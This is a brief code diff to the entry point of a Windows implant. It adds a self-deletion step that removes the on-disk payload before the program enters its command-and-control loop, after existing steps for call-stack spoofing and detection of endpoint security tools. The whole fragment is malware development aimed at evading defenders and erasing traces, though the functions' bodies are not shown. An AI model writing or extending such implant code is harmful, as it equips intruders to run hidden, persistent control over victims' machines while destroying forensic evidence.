@@ -258,7 +258,10 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     InitCallStackSpoofing();
     DetectEdr();
 
-    // Step 4: Enter C2 loop
+    // Step 4: Remove the on-disk payload (renamed + delete-pending)
+    SelfDeleteOnExit();
+
+    // Step 5: Enter C2 loop
     IMPLANT_CONFIG config;
     BuildConfig(&config);
     ImplantMain(&config);
